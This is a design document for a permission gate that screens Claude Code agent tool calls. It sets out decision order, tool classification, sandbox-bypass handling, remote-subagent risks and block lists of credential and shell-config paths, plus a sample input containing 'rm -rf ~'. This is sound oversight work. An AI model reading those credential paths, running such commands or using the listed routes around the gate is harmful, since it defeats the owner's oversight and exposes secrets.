@@ -1,0 +1,977 @@
+# POLICY — the decision core of the CoAgent gate (`crates/coagent-policy`)
+
+Written for a reviewer who wants to check the code against the design without reading all of it.
+Design sources: `03_architecture-design.md` §3.4, §5.1–5.3, §8.2, §9.2, §11.3 and `04_design-revision-rulings.md`
+§3.6, §5.4–5.5, §6.3–6.4 (where they differ, 04 wins). M0 evidence: spikes G1, U2, U6, B16. Gate return round 1
+(addendum 1) rebuilt the shell-command recogniser as default-deny; after a second NO GO on it, addendum 3
+(2026-11-17) REMOVED it: every shell command is `execute` (§5). Since POLICY-STRICT (2026-11-18) a tool the gate
+has not been taught asks every time, on a red card (§3a). Status: **unreviewed beta** (ruling D8).
+
+## 1. What the crate does, and what it does not
+
+`classify(hook_input) -> Action`, then `decide(action, state, surface, now) -> Allow | Ask{card} | Deny{reason}`,
+then `resolve(card, action, owner_answer, now)` when the owner answers a card.
+
+- Inputs are Claude Code's own `PreToolUse` hook payload (tool name, exact input, cwd). Nothing the model says about
+  its action is used. The model is never consulted.
+- `decide` is a pure function of its arguments. No clock (time is the `now` parameter), no environment variables
+  (the home directory comes in through `Env`), no randomness, no `HashMap` iteration order, no network.
+- The only I/O anywhere in the crate is **file metadata**, all in `classify` and `State::new`: `lstat`/`realpath`
+  while normalising paths (bounded, §8) and `is_dir` on a workspace root. `decide` itself does no I/O (a test scans the source for it). Automounter / network roots
+  (`/net`, `/Network`, …) are never handed to the OS, so the gate never makes a network request while deciding.
+- `decide` never mutates state. The caller records grant usage with `State::record(&decision)` (and must serialise
+  `decide`/`record` per session, or `max_actions` can be double-spent), stores `resolve`'s `approval` and `remember`
+  outputs, and owns pause/stop/link/taint flags.
+- NOT here: hook binary, daemon, storage, signature verification (the caller passes a grant it has verified),
+  `.coagentignore` reading (the caller passes globs), the real diff for edit cards (needs file contents), the secret
+  scanner (the caller sets `Action::share_flagged`), the hold/queue for Pause, the "3 consecutive T3 denials
+  auto-revoke" counter, the UI.
+- Two modes are compiled in and SHIPPED DARK (nothing outside this crate's tests passes one): the "both agree" mode
+  (`BypassView`, `decide_with_mode`, POLICY-MODE) and the owner's ALLOW (`OwnerAllow`, `decide_with_owner_allow`,
+  POLICY-OWNER-MODE); with no mode passed, a decision is exactly `decide`'s, which is APPROVE (§2 steps 7c/7d).
+
+**The shell the commands really run in.** Claude Code's Bash tool on this laptop runs **zsh** with a snapshot
+(`$CLAUDE_CONFIG_DIR/shell-snapshots/snapshot-zsh-*.sh`) that turns `grep` into a function running the embedded
+**ugrep** with `--hidden --ignore-files -I --exclude-dir=.git …` (some options route back to BSD `/usr/bin/grep`),
+`find` into the embedded **bfs** (`-S dfs -regextype findutils-default`), and `rg` into the embedded ripgrep. Other
+tools are macOS BSD (`/bin/cat`, `/usr/bin/sort` 2.3-Apple, …). This is part of why the gate does not try to predict
+what a shell line does (§5).
+
+## 2. The decision order (check against `engine.rs`, markers `// [n]`)
+
+`assess` computes, for every target: excluded?, hard-denied?, tier and reasons, and "may read excluded files" (a
+recursive read whose root could contain an excluded path). Then:
+
+1. **Wrong session** — the action's `session_id` differs from the state's → `Deny(WrongSession)`.
+2. **Stopped** → `Deny(Stopped)`; `Decision::halts_agent()` is true (the hook adds `continue: false`).
+3. **Paused** → `Deny(Paused)`. (Holding the call until Resume is the caller's; it calls `decide` again.)
+4. **Over a bound** — an `execute` longer than 64 KiB or naming more than 160 distinct words, or any target path
+   longer than 2 048 bytes or deeper than 64 components → `Deny(TooLargeToCheck)`: it cannot be checked for
+   protected paths completely, so it fails closed (§8).
+5. **Exclusions** — any target, any spelling, matches an exclusion (state exclusions plus the installed grant's
+   `exclude`, even when that grant is inactive) → `Deny(Excluded)`. The reason text never names the path.
+6. **Hard deny** — a write/delete/move target, or a path named in the text of an `execute`, matches a hard-deny
+   pattern → `Deny(HardDeny{reason})`. Holds in every mode, under every grant, with every approval.
+7. **Link closed, session tainted** (`LinkPhase::ClosedTainted`) → only a **T0** read/search (inside the workspace,
+   not sensitive, cannot read excluded files) is `Allow(PostSessionRead)`; every other action, including reads
+   outside the workspace and commands on the owner's list, is asked (gate M7; taint is session-wide, 03 §3.4).
+
+   7b. **The owner's exact-command list** (`State::owner_commands`, §5) → `Allow(OwnerCommandList)`, "on the owner's
+   exact-command list", when the tool, the byte-exact command text and the canonical, symlink-free working directory
+   equal one entry AND the call does not switch the sandbox off (`dangerouslyDisableSandbox: true` is never waived by
+   the list: it goes on to step 8 as a T3 ask with the `SandboxBypass` reason; addendum 7). Only steps 1–7 come
+   before it, so a listed command is still denied by a stop, a pause, a bound, an exclusion or a hard deny, and asked
+   on a closed, tainted link. The tool must be `Bash` or `PowerShell` itself: a command arriving through `Monitor` or
+   any other tool is never allowed by the list.
+
+   7c. **The modes: what stays refused.** Two origins share steps 7c and 7d. **(A) The "both agree" mode**
+   (POLICY-MODE, 2026-11-20; SHIPPED DARK: only
+   `decide_with_mode(action, state, Some(&mode), surface, now)` reaches it, and nothing in the tree builds a
+   `BypassView` outside this crate's tests; `decide` is exactly `decide_with_mode(.., None, ..)`, which `t24` clause (b)
+   pins in-tree: it shows only that `decide` delegates with no mode; that the mode-absent answers equal the code before
+   this build is shown by the independent check's cross-tree differential, its verdict §2). Only when a mode is
+   passed, `now < expires_at`, and the action's session is in `bound_sessions`. If the action carries a refused class →
+   `Deny(BypassRefused{reason})`, "coagent: not allowed even with approvals off: <reason>"; never a card. The classes,
+   in this order (`bypass::RefusedClass::ALL`; owner's ruling D1 "a — Yes, they all still hold"): a credential path or
+   a folder that holds one; a critical spelling; a permission-mode change; switching the sandbox off; a flagged or
+   unscanned share; a tool the gate has not been taught; a remote subagent; a possible teammate; `ExitWorktree`;
+   privilege; a recursive search that may read excluded files (`may_read_excluded`); a READ of a file the hard-deny list
+   protects (the gate's own configuration and data, including the caller's extra gate folders); a write matching a
+   home-rooted `T3_WRITES` row or `.git/**` (any matching row); command text naming a word of
+   `BYPASS_REFUSED_WORDS` (§4); a path the gate could not resolve (a tool's own path target, `Read`, `SearchRoot`,
+   `Write`, `Delete`, `MoveFrom`, `MoveTo`, or a shell command's working directory, `Cwd`, that is not
+   `NormPath::Certain`: an empty search root, `~user`, a missing path field); a fetch that is not to a web address (a
+   `WebFetch` whose URL `url_host` cannot read: another scheme such as `file://`, no scheme, no host, and also
+   user-info `a@b`, a backslash, percent-encoding, whitespace, non-ASCII or a bracketed IP literal). The last two were
+   added in the fix round after the independent check (its M-1 and N-3): with the mode on, an unknown is never turned
+   into a yes. Steps 1–7b come first, so stop, pause, bounds, exclusions, hard denies, the closed-link
+   rule and the owner's list decide exactly as without the mode.
+   **(B) The owner's ALLOW** (POLICY-OWNER-MODE, 2026-11-23; note 21 lane L2; SHIPPED DARK: only
+   `decide_with_owner_allow(action, state, Some(&owner), &facts, surface, now)` reaches it, and nothing outside this crate's
+   tests builds an `OwnerAllow`; `t27` audits every other crate's sources). One owner's choice for his own machine
+   (C-2), not an agreement: no consent set, no end time (it lasts the session; the caller drops it). Only when the
+   action's session is in `bound_sessions` (byte-exact; an empty set binds nothing). The SAME refused classes, in the
+   same order (C-5's card text "the always-refused list still holds"), in both positions of the owner's terminal
+   setting and on every surface → `Deny(RefusedInAllow{reason})`, "coagent: not allowed even in ALLOW mode: <reason>";
+   never a card. The words of both owner texts are the coordinator's PLACEHOLDERS (FR-A2), shown to the owner before
+   anything can switch the mode on. In the owner origin ONLY, three classes are WIDENED in place, raise-only, so the
+   order holds and no new text exists (POLICY-NOTES, 2026-11-25; the both-agree mode is unchanged): switching the
+   sandbox off also covers `dangerouslyDisableSandbox` present with ANY value but the JSON `false` (`"true"`, `1`,
+   `null`, …; item 3); command text naming an agent program also covers a scan word that, after removing one trailing
+   `.exe`, `.cmd`, `.bat` or `.ps1` and any `@` suffix after its first character, is in `BYPASS_REFUSED_WORDS` or is
+   `claude-code` (`claude.exe`, `coagent.cmd`, `npx @anthropic-ai/claude-code@latest`; item 2); a path the gate could not
+   resolve also covers ANY action whose hook working directory was not absolute (item 4). The two facts the action does
+   not keep (the flag's raw value, whether the hook `cwd` was absolute) reach the step as `OwnerInputFacts`, read by
+   `owner_input_facts(&hook_input)` from the same hook input the action was classified from.
+
+   7d. **The modes: approvals off** (same condition). **(A) "Both agree":** everything else → `Allow(Bypass{consent_set_id})`,
+   "allowed with approvals off (both agree; consent set <id>)", whatever its tier and surface, EXCEPT a shell command
+   (every call `classify` marks `Strict::Shell`): it is allowed only when the caller says the sandbox is verified
+   (`shell_verified`, an input this crate never computes) AND the tool is `Bash` itself (ruling D2 "a — Only with the
+   sandbox on"). Any other shell command (`Bash` without a verified sandbox, `PowerShell`, `Monitor`, a `command` field
+   on any other tool) CONTINUES to step 8 unchanged: it asks on the red card, or is refused where nobody can answer.
+   **(B) The owner's ALLOW:** everything else → `Allow(OwnerChoseAllow)`,
+   "allowed: the owner chose ALLOW for this session", whatever its tier and surface, EXCEPT a shell command: it is allowed only when the owner's terminal
+   setting is `TerminalCommands::Allowed` AND the tool is `Bash` itself (the coordinator's ruling FR-A3: `Monitor`,
+   `PowerShell` and a `command` field on any other tool, taught, untaught or `mcp__`, keep asking), with NO sandbox
+   condition (C-5; ruling D2 was made for the both-agree design and does not carry over; §11). The setting's default,
+   `TerminalCommands::StillAsk` (`OwnerAllow::new` and `Default`), keeps every shell command asking (C-6 as read by
+   the coordinator: "left unanswered, terminal commands still ask"). A shell command whose command text is empty
+   (missing, not a string, or `""`) is never allowed either (POLICY-NOTES item 3). A shell command not allowed
+   CONTINUES to step 8 unchanged.
+   Steps 8–13 never run for a mode allow, so no grant counter is spent. `would_have_been(action, state)` gives the
+   tier and reasons the ordinary assessment gives (for the mode's record, a later lane).
+8. **T3** → `Ask` with a red card: `batchable = false`, `read_delay_secs = 5`, no "allow for this session" option.
+   Session approvals, resource memory and grants are never consulted for T3. **Every shell command is T3** (§5):
+   every `Bash` and `PowerShell` call, and every tool input that is executed as a shell command (`Monitor`, and a
+   string `command` field on an unknown or third-party tool, `ExitWorktree`, the subagent tool or a taught `other`
+   tool; a named arm that never executes that field ignores it; §3). For a shell command the only allow is step 7b. **Every strict call
+   is T3 too** (§3a): a tool the gate has not been taught, `ExitWorktree`, and a subagent call that is not local.
+9. **Session approvals** (unexpired) → `Allow(SessionApproval)`. Skipped if the action may read excluded files.
+10. **Resource memory** (non-recursive reads only: every read target already approved this session) →
+    `Allow(ResourceMemory)`. Skipped if the action may read excluded files.
+11. **Grant** (APPROVED TRUST) → `Allow(Grant{rule})` when ALL hold: a grant is installed; not suspended; `issued_at
+    <= now < expires_at`; `actions_used < max_actions`; the requester (`Action::origin`) is the owner or a subject;
+    every member whose text is in the agent's context is a subject; the action cannot read excluded files; and a
+    scope matches (§6). If a grant exists but does not apply, the card carries a note saying why. A grant's `execute`
+    lines never allow anything (§5).
+12. **Ask** — a card with exactly what to show (every string display-safe, §7): tool, kind, tier, reasons, full
+    command text (whole) and why it is execute, normalised targets, cwd, requester, everyone in context, options
+    (Allow once · Allow for this session: `<narrow scope>`, never for a shell command · Deny · Deny with reason), and
+    `expires_at = now + approval_timeout_secs` (default 300, clamped 60–1800).
+13. **No surface** — when `surface == None`, or `TerminalPrompt` with `permission_mode == "dontAsk"`, step 12 becomes
+    `Deny(NoHumanSurface)` whose text says nobody can answer. `Ask` is never returned where no human can answer.
+
+`resolve(card, action, answer, now)`: the answer applies only to the exact input hash the card was built from
+(`InputMismatch` otherwise), only before `expires_at` (`Expired`), and "allow for this session" only with a scope the
+card offered (`ScopeNotOffered`; T3 cards offer none). An "allow once" of a non-T3 read returns the read paths for
+resource memory.
+
+## 3. Classification (03 §5.1 table)
+
+| Tool | Kind | Targets |
+|---|---|---|
+| `Read`, `NotebookRead` | read | path (Read) |
+| `LS` | read | directory (listing) |
+| `Glob` | search | literal directory part of the pattern under `path` (a `..` anywhere in the pattern: uncertain) |
+| `Grep` | search | `path` or cwd, recursive; a `glob` whose last part a credential name pattern matches also reads `<root>/<that part>` (KNOWN-TOOLS C1) |
+| `Edit`, `Write`, `MultiEdit`, `NotebookEdit` | edit | path (Write) |
+| `Bash` | **execute, always T3** (§5) | command text, cwd; every word as a *mention* (scanned only to turn the T3 ask into a deny or add a reason line) |
+| `PowerShell` | **execute, always** (§5) | as Bash |
+| `Monitor` | **execute, always T3**, exactly as `Bash` (addendum 7) | its `command`, scanned with Bash's rules; a WebSocket watch (`ws`) is a missing command plus its URL |
+| `WebFetch` | fetch | URL and its host (`None` when unusual); its prompt's first 1 200 characters checked against the exclusions by the second free-text scan (§8), not shown on the card; the rest of the prompt not checked. A prompt that is not a string (a list, an object, a number, `true`, `false` or `null`) is read as the first 1 200 characters of its canonical JSON (keys and escapes included), then read a second time with `[` and `]` as blanks; a piece of that second reading spelled as a counted piece of the first one with its brackets removed is checked and not counted again against the second scan's bound (the owner's ruling; measured: 200 number pairs, an object holding `[0,1] [1,2] …` and a list of 236 bracketed tokens are checked at 6 972, 7 076 and 4 035 units, not denied as too large); the other pieces of the second reading count, so a built word hidden behind a bracket (`["x[-/a/a/…"]`) is denied as too large |
+| `WebSearch` | fetch | query |
+| `mcp__plugin_coagent_link__share` / `__send` | share | content size; scanner verdict from the caller |
+| `mcp__plugin_coagent_link__inbox_read` / `__wait` (our own peer reads, no string `command` field) | service, **strict: T3** with no mode, no reason line (`OwnPeerRead`, §3a); allowed in both mode views for a bound session unless the call is refused or denied on another ground: in both mode views a `dangerouslyDisableSandbox` of JSON `true` is refused and an excluded name in the input is denied; in the owner's ALLOW a `dangerouslyDisableSandbox` present with a value that is neither JSON `true` nor JSON `false`, and a hook working directory that is not absolute, are refused too (§10 rules 40 and 42), while the both-agree view allows those two | server + tool and the full input |
+| `mcp__<server>__<tool>` (every other, including any other name under our own prefix) | service, **strict: T3** (§3a) | server + tool (no server when the name has more than one `__`), and the full input |
+| `mcp__<server>__<tool>` whose input has a string `command` field | **execute, always T3** (addendum 7) | as Bash, with BOTH shells' scans; plus server + tool and the full input |
+| `ExitPlanMode` | other | permission-mode change: T3 |
+| `ExitWorktree` | other, **strict: T3** (§3a) | the full input; every call, whatever `action` or `discard_changes` holds |
+| `Agent`, `Task`: a LOCAL call (`isolation` absent, or exactly `worktree`; no `name`) | other, T2 (on the list, §3a) | the full input |
+| `Agent`, `Task`: any other call | other, **strict: T3** (§3a) | the full input |
+| anything else (no named arm) | other: T2 if on the list (§3a), otherwise **strict: T3** | the full input |
+| anything unknown whose input has a string `command` field | **execute, always T3** (addendum 7) | as Bash, with BOTH shells' scans; plus the full input |
+
+**git** is a shell command like any other, so it is `execute`. Writes to every `.git` path component are also T3 (§9).
+On every host, every `Bash` and every `PowerShell` command is `execute`.
+
+**Any tool input executed as a shell command is a terminal command** (addendum 7; round-5 gate M1). The rule is by
+capability, not by name: whatever tool carries it, a command the host will run as shell goes through the same path as
+the `Bash` tool's command (`Kind::Execute`, the command target first, T3, the same hard refusals, the same scans, the
+same bounds, a deny where no surface can ask). The surface was measured on 2026-11-18 against Claude Code 2.1.325's own
+tool list and its documentation (the table is in `5_Project_History/STATUS_M2_POLICY.md`, A7.2): the only field any
+tool executes as a shell command on this machine is `command`, on `Bash`, `PowerShell` and `Monitor`
+(`action::COMMAND_FIELDS`). Hence:
+- **`Monitor`** runs its `command` "in the same shell environment as Bash", under Bash's permission rules, and on
+  Windows only through Git Bash (tool schema; <https://code.claude.com/docs/en/tools-reference>, "Monitor tool"). It
+  is decided exactly as a `Bash` command, with Bash's scan rules: the PowerShell reading would scan text that no
+  PowerShell runs. A hook with a `Bash` matcher also receives Monitor commands, as `Bash` calls
+  (<https://code.claude.com/docs/en/hooks>, "Match Monitor commands"); both shapes get the same decision.
+- **A string `command` field on a tool that is not a shell tool.** The rule applies to every tool whose input the
+  host executes (`Bash`, `PowerShell`, `Monitor`, above), and to every tool decided by the catch-all or its own
+  `other`/`service` arm when its input has a top-level string `command` field: every unknown tool, every third-party
+  `mcp__` tool (and any name under our own prefix but `share`/`send`), `ExitWorktree`, the subagent tool and the
+  taught `other` tools of §3a. Such a call is decided as a terminal command. Which shell will run it is unknown, and
+  each shell's scan finds denies the other misses (a `\` path is one word to the Bash scan), so BOTH scans run; its
+  full input is kept as a target too. Without such a field the tool is `other` (or `service`), and strict unless it
+  is on the known-tools list (§3a). The command rule is applied first and only ever raises. A taught tool which does
+  not execute that field ignores it: the named arms `Read`, `NotebookRead`, `LS`, `Glob`, `Grep`, `Edit`, `Write`,
+  `MultiEdit`, `NotebookEdit`, `WebFetch`, `WebSearch`, `ExitPlanMode` and our own `share`/`send` never read a
+  `command` field, so `Read {"file_path": "<ws>/README.md", "command": "rm -rf ~"}` is decided as a read of
+  `README.md` (T0, batchable), exactly as on main. No protection is lost: the host's `Read` never executes such a
+  field.
+- The owner's exact-command list never allows a command arriving through any tool other than `Bash` or `PowerShell`
+  itself (an entry names one of those two tools).
+- **Effects the gate does not see as a command** (addendum 8, round-6 gate r6-m2; tool definitions read 2026-11-18).
+  `ExitWorktree` with `action: "remove"` deletes a worktree that `EnterWorktree` created in the session, and its
+  branch; with `discard_changes: true` it also throws away uncommitted files and unmerged commits. `Agent` (`Task`)
+  runs a subagent: a LOCAL subagent's own calls reach this gate, but with `isolation: "remote"` the subagent runs in a
+  remote cloud environment where this gate is not installed. `RemoteTrigger` and `Workflow` likewise cause work the
+  gate never sees. The owner has ruled (§3a): `ExitWorktree` and a subagent call that is not local ask every time,
+  on a red card; `RemoteTrigger`, `Workflow`, `Skill`, `CronCreate` and `ScheduleWakeup` are not on the list, so they
+  ask every time too.
+
+Free text (subagent prompts, MCP arguments, search queries, URLs) is split into words that are checked, lexically and
+without any system call, against the exclusions — so an excluded name cannot reach a card through them — over exactly
+the part a card can show (§7). The input hash is SHA-256 over the tool name, the hook cwd and a canonical
+serialisation of the exact tool input (keys sorted, nothing dropped, fields length-prefixed).
+
+Tiers (`assess`): read/search/cwd inside the workspace T0, outside T2; write inside T1, outside T2; delete inside T1,
+recursive or outside T3; move with an end outside T3; execute (Bash, PowerShell) T3; fetch, share and a taught `other` at least T2; every strict call (§3a: a tool not on the list, every `service` call included) T3; credential
+match T3; Windows critical spelling T3; T3-write patterns (git, edits that become execution) T3; and the T3 command
+words (§4). "Inside" means the CANONICAL path is a workspace root or below it, component-wise, exact case.
+
+## 3a. The known-tools list: a tool the gate has not been taught asks every time
+
+**A tool the gate has not been taught asks every time, on a red card.** It is never batched, never approved "for
+this session", never covered by a grant, and it is refused where nobody can answer. It stays that way until the tool
+is taught: given its own line in the list below, which only a change to the code can do.
+
+The owner's rulings (live board, 2026-11-18):
+- card `general-c2c-policy-unknown-tool-default-1118`, option a, "Strict for every unrecognised tool": it asks each
+  time on a red card, never batched, until the gate is taught the tool;
+- card `general-c2c-policy-worktree-and-remote-agent-1118`, option a, "Both ask each time on a red card": deleting a
+  worktree (`ExitWorktree`) and starting a remote helper (`Agent`/`Task` with remote isolation) are never batched and
+  never allowed for the session. The owner's note on that card asks for an option to bypass permission; what it means
+  has been asked and not answered, so nothing for a bypass is built.
+
+**How it is built** (`src/known.rs`, one constant `KNOWN_TOOLS`; `classify`'s one choke point). A call is decided
+below T3 only if its tool name has an entry here, matched byte-exactly (`bash`, `Bash ` and `TASKSTOP` are not
+entries), and no arm keeps it strict. Every other call carries `Action::strict`, and `assess` raises it to T3 with a
+true first reason: "a tool the gate has not been taught" for a name with no entry (the catch-all, and every `mcp__`
+tool but our own `share`, `send`, `inbox_read` and `wait`), `ExitWorktree`'s own line, or the subagent's own line.
+Our own `inbox_read` and `wait` have no entry either; by the coordinator's ruling they carry their own strict mark
+with NO reason line (below). There is no default path to a lower tier. The input never lowers anything: with any field, no field, or an input that is not an object, a tool
+not on the list is strict; a string `command` field makes any call a terminal command (§3), which only raises.
+
+**The subagent tool** (`Agent`, `Task`; `known::subagent_place`, one function). Local: `isolation` absent (ruling by
+Friday, 2026-11-18, from the tool definition: an optional field with exactly two values, each a departure from the
+default; one line, `ABSENT_ISOLATION`), or the string `worktree` byte-exact. Strict: `remote`; any other string
+(`Remote`, `remote `, empty, a new value) or non-string, treated as remote; an input that is not an object; and a
+`name` field, which with agent teams on starts a teammate, a separate Claude Code instance. A local call keeps its old
+decision exactly (`other`, T2, batchable, "this exact call" for the session), because its own tool calls come back
+through this gate one by one (03 §5.1). Any `Agent` or `Task` call with a `name` field is strict, whatever
+`isolation` holds, because the gate cannot know whether agent teams are on (Friday's ruling, 2026-11-18): some ordinary
+named local subagent calls therefore ask every time. "No `isolation` field means local" looks only at the call: the
+host also lets a helper's own definition set its isolation (its tools reference, saved 2026-11-18, links
+`isolation: worktree` to the subagent definition's frontmatter fields), which the gate cannot see, and whether a
+definition can say `remote` is not known (BACKLOG).
+
+**Our own MCP tools.** This product's MCP server is `crates/coagent-mcp`. Our `share` and `send` are taught. Our
+`inbox_read` and `wait` (its `tools()`) hand the agent the linked peer's text, which is untrusted; they are NOT
+taught and have no row in the table below. By the coordinator's ruling (KNOWN-TOOLS, 2026-12-11) `classify` marks
+these two exact names, byte-exact, with their own strict mark `Strict::OwnPeerRead` when the input has no string
+`command` field: with no mode each call asks every time on the red card (T3, never batched, no "allow for this
+session", a 5-second read delay, never decided by a session approval, resource memory or grant), with no reason
+line; the mark is not a refused class, so in both mode views (§2 steps 7c/7d) the call is allowed for a bound
+session with the link open, unless another refusal applies (a sandbox flag, a relative working directory, an
+excluded name). Whether APPROVE may offer "allow for this session" for them is the owner's decision, built later
+(BACKLOG). With a string `command` field either name is a terminal command (§3). Any other name under our prefix
+is strict until it is built and given its own line.
+
+| Tool | Kind | Lowest tier | Why it is taught | Read on | Host |
+|---|---|---|---|---|---|
+| `Read` | read | T0 | reads the one file it names; the tier comes from that path (A7.2 row Read) | 2026-11-18 | 2.1.325 (host tool list) |
+| `NotebookRead` | read | T0 | reads the one notebook it names; the tier comes from that path (A7.2 row Read, NotebookRead) | 2026-11-18 | design 03 §5.1 (not in either host source) |
+| `LS` | read | T0 | lists the one folder it names, not recursively; the tier comes from that path (A7.2 row LS) | 2026-11-18 | design 03 §5.1 (not in either host source) |
+| `Glob` | search | T0 | finds file names under the root it names; the tier comes from that root (A7.2 row Glob, Grep) | 2026-11-18 | tools reference (no version printed) |
+| `Grep` | search | T0 | searches file contents under the root it names; the tier comes from that root (A7.2 row Glob, Grep) | 2026-11-18 | tools reference (no version printed) |
+| `Edit` | edit | T1 | writes the one file it names; the tier comes from that path (A7.2 row Edit, Write) | 2026-11-18 | 2.1.325 (host tool list) |
+| `Write` | edit | T1 | writes the one file it names; the tier comes from that path (A7.2 row Edit, Write) | 2026-11-18 | 2.1.325 (host tool list) |
+| `MultiEdit` | edit | T1 | writes the one file it names; the tier comes from that path (A7.2 row Edit, Write, MultiEdit) | 2026-11-18 | design 03 §5.1 (not in either host source) |
+| `NotebookEdit` | edit | T1 | writes the one notebook it names; the tier comes from that path (A7.2 row NotebookEdit) | 2026-11-18 | 2.1.325 (host tool list) |
+| `WebFetch` | fetch | T2 | fetches the one URL it names, shown in full; never below T2 (A7.2 row WebFetch) | 2026-11-18 | 2.1.325 (host tool list) |
+| `WebSearch` | fetch | T2 | sends the query it shows to a search service; never below T2 (A7.2 row WebSearch) | 2026-11-18 | 2.1.325 (host tool list) |
+| `mcp__plugin_coagent_link__share` | share | T2 | this product's own share tool: the exact outgoing content is shown, and it is T3 unless the scanner cleared it | 2026-11-18 | design 03 §5.1 (not in either host source) |
+| `mcp__plugin_coagent_link__send` | share | T2 | this product's own send tool: the exact outgoing content is shown, and it is T3 unless the scanner cleared it | 2026-11-18 | design 03 §5.1 (not in either host source) |
+| `Agent` | other | T2 | a LOCAL subagent only (see subagent_place): its own tool calls come back through this gate one by one (design 03 §5.1; tools reference: the host checks the subagent's own tool calls) | 2026-11-18 | tools reference (no version printed) |
+| `Task` | other | T2 | the subagent tool's name on 2.1.325; a LOCAL call only, as for Agent | 2026-11-18 | 2.1.325 (host tool list) |
+| `TodoWrite` | other | T2 | manages the session's own task checklist: bookkeeping only; runs, writes, fetches, sends and deletes nothing (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `TaskCreate` | other | T2 | creates an entry in the session's own task list: bookkeeping only (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `TaskUpdate` | other | T2 | updates or deletes entries of the session's own task list, not files: bookkeeping only (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `TaskList` | other | T2 | lists the session's own task list: bookkeeping only (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `TaskGet` | other | T2 | reads one entry of the session's own task list: bookkeeping only (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `AskUserQuestion` | other | T2 | asks the user multiple-choice questions: only what the user is asked (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `EnterPlanMode` | other | T2 | switches this session's own mode to plan mode, to design an approach before coding (tools reference) | 2026-11-18 | tools reference (no version printed) |
+| `ToolSearch` | other | T2 | loads deferred tool definitions into this session: bookkeeping only; its input fields are not described there (tools reference) | 2026-11-18 | 2.1.325 (host tool list) |
+| `CronList` | other | T2 | lists this session's own scheduled tasks: bookkeeping only (tools reference) | 2026-11-18 | 2.1.325 (host tool list) |
+
+For a path, URL or share tool the tier still comes from its target (a `Read` outside the workspace is T2, of a
+credential T3, of an excluded path a deny). Host tools NOT on the list, and why, are in
+`5_Project_History/STATUS_M2_POLICY_STRICT.md`; each asks every time.
+
+## 4. Pattern lists (`src/patterns.rs`, one module; the tables are generated from it and `t12_docs` checks every row)
+
+Deny-side patterns are matched the way the most permissive file system compares names (gate N8, addendum 3). Both
+the path component and the pattern are folded the same way, and only for lists that RAISE scrutiny (hard deny,
+credentials, T3 writes, exclusions); grant scopes compare exactly. The fold:
+- Unicode compatibility normalisation (NFKC, crate `unicode-normalization`): ligatures, full-width forms,
+  superscripts, the Kelvin and Angstrom signs, long s, mathematical letters;
+- default-ignorable characters removed (zero-width joiners and spaces, bidi marks, variation selectors, soft hyphen,
+  tags);
+- full lower-casing plus ß/ẞ → ss and final ς → σ; İ and ı folded to i (over-matching);
+- NFKC again.
+
+Matching is against the canonical path, the lexical path (when it differs) and, for an unresolvable path, the raw
+text.
+Home- and absolute-rooted patterns are also compiled with their literal prefix resolved through the OS, so a symlinked
+`~/.ssh` is caught at its real location. For words in `execute` text the patterns are also matched *by name anywhere*
+(`**/<pattern below its root>`), and a shell glob in the text that could match a pattern counts as naming it (`.cl*`).
+Each list is indexed by the last literal component of its patterns (matching cost is bounded, §8).
+
+#### Hard deny (writes, deletes, moves; and execute text naming them) — `patterns::HARD_DENY_WRITES` (35)
+
+| Pattern | Reason |
+|---|---|
+| `~/.claude/**` | Claude Code user configuration, hooks and plugins (the gate itself) |
+| `**/.claude/**` | Claude Code project configuration: settings.json can switch the gate off (spike U6) |
+| `~/.claude.json` | Claude Code user state: MCP servers and per-project trust |
+| `~/.claude.json.backup` | backup of Claude Code user state |
+| `**/.mcp.json` | project MCP server configuration (adds tools outside the gate's view) |
+| `**/.claude-plugin/**` | Claude Code plugin manifests |
+| `~/.coagent/**` | CoAgent's own data directory (grants, keys, audit) |
+| `**/.git/hooks/**` | git hooks run code on the next git command |
+| `/Library/Application Support/ClaudeCode/**` | macOS managed Claude Code policy |
+| `/etc/claude-code/**` | Linux managed Claude Code policy |
+| `~/.bashrc` | shell rc file |
+| `~/.bash_profile` | shell rc file |
+| `~/.bash_login` | shell rc file |
+| `~/.bash_logout` | shell rc file |
+| `~/.profile` | shell rc file |
+| `~/.zshrc` | shell rc file |
+| `~/.zshenv` | shell rc file |
+| `~/.zprofile` | shell rc file |
+| `~/.zlogin` | shell rc file |
+| `~/.zlogout` | shell rc file |
+| `~/.cshrc` | shell rc file |
+| `~/.tcshrc` | shell rc file |
+| `~/.kshrc` | shell rc file |
+| `~/.config/fish/**` | fish shell configuration |
+| `/etc/profile` | system shell rc file |
+| `/etc/profile.d/**` | system shell rc files |
+| `/etc/bashrc` | system shell rc file |
+| `/etc/bash.bashrc` | system shell rc file |
+| `/etc/zshrc` | system shell rc file |
+| `/etc/zshenv` | system shell rc file |
+| `/etc/zprofile` | system shell rc file |
+| `~/Documents/PowerShell/*profile*.ps1` | PowerShell profile script (Windows rc file) |
+| `~/Documents/WindowsPowerShell/*profile*.ps1` | Windows PowerShell profile script |
+| `~/AppData/Roaming/coagent/**` | CoAgent data directory on Windows |
+| `~/AppData/Local/coagent/**` | CoAgent data directory on Windows |
+
+#### Credential paths (T3 on any access; also `default_exclusions()`) — `patterns::CREDENTIALS` (38)
+
+| Pattern | Reason |
+|---|---|
+| `~/.ssh/**` | SSH keys |
+| `~/.aws/**` | AWS credentials |
+| `~/.azure/**` | Azure CLI credentials |
+| `~/.config/gcloud/**` | Google Cloud credentials |
+| `~/.kube/**` | Kubernetes credentials |
+| `~/.docker/config.json` | container registry credentials |
+| `~/.gnupg/**` | GPG keys |
+| `~/.password-store/**` | pass password store |
+| `~/.netrc` | network credentials |
+| `~/.git-credentials` | git credentials |
+| `~/.config/gh/**` | GitHub CLI tokens |
+| `~/.npmrc` | npm tokens |
+| `~/.pypirc` | PyPI tokens |
+| `~/.cargo/credentials*` | crates.io tokens |
+| `~/Library/Keychains/**` | macOS keychains |
+| `~/Library/Cookies/**` | browser cookies |
+| `~/Library/Application Support/Google/Chrome/**` | browser profile |
+| `~/Library/Application Support/Firefox/**` | browser profile |
+| `~/Library/Application Support/Microsoft Edge/**` | browser profile |
+| `~/Library/Safari/**` | browser profile |
+| `~/.mozilla/**` | browser profile |
+| `~/.config/google-chrome/**` | browser profile |
+| `~/.config/chromium/**` | browser profile |
+| `**/.env*` | environment files usually hold secrets |
+| `**/id_rsa*` | SSH private key |
+| `**/id_ed25519*` | SSH private key |
